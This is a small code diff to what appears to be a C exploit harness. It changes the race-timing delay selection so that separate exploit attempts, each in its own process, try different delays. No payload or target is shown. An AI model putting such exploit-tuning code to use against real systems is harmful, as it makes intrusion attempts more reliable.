@@ -1330,7 +1330,14 @@ int app_trigger_fops_slide_route(void) {
   }
 #endif
   if (!forced_delay && !delay) {
-    delay = delays[delay_index % (sizeof(delays) / sizeof(delays[0]))];
+    /*
+     * Each exploit attempt runs in its own process, so a plain static
+     * index would stick to delays[0] forever (every attempt was observed
+     * using delay=70000). Mix in the pid so consecutive attempts cover
+     * different race timings; all table entries remain author-approved.
+     */
+    size_t count = sizeof(delays) / sizeof(delays[0]);
+    delay = delays[(delay_index + (size_t)(getpid() % 64)) % count];
   }
   delay_index++;
   char delay_arg[16];
